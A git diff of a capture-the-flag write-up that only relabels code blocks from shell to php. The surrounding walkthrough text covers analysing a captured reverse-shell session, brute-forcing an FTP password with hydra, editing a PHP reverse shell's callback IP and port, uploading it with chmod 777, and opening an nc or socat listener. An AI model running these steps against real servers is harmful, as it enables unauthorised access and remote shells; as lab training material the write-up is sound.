@@ -18,7 +18,7 @@ From my understanding the code will make the target server create an outbound TC
 When i know code is about TCP then i filter all of TCP traffic and follow the tcp stream.
 In the stream you will found the log of connection that hacker do.
 
-```shell
+```php
 whoami
 
 www-data
@@ -68,7 +68,7 @@ First hacker has change jenny password.I use "hydra" tool from Van Hauser to bru
 
 Next lab will give hints to change important value in shell.php.
 Look back to the file and you will see.
-```shell
+```php
 set_time_limit (0);
 $VERSION = "1.0";
 $ip = '192.168.0.147';  // CHANGE THIS (e.g., your IP address)
@@ -76,7 +76,7 @@ $port = 80;         // CHANGE THIS
 ```
 The $ip is your listener IP address that the target server will connect back to, and $port is the TCP port your listener is waiting on (e.g., 56123).
 Change it and login to jenny by new password you got and do similar way to upload your new shell.php
-```shell
+```php
 ftp jenny@10.48.191.127
 
 Password:987654321
@@ -91,7 +91,7 @@ site chmod 777 shell.php             // make it can execute in web server
 ```
 ![h4cked](images/web.png)
 Go to website and execute in path. (ERROR: Shell connection terminated) mean it can't connect to shell we need to create listener first.
-```shell
+```php
 socat TCP-LISTEN:56123,bind=192.168.131.66,range=10.48.191.127/32,fork STDOUT
 //*note it can also use "nc -lvnp 56123" to create listener it have same result
 
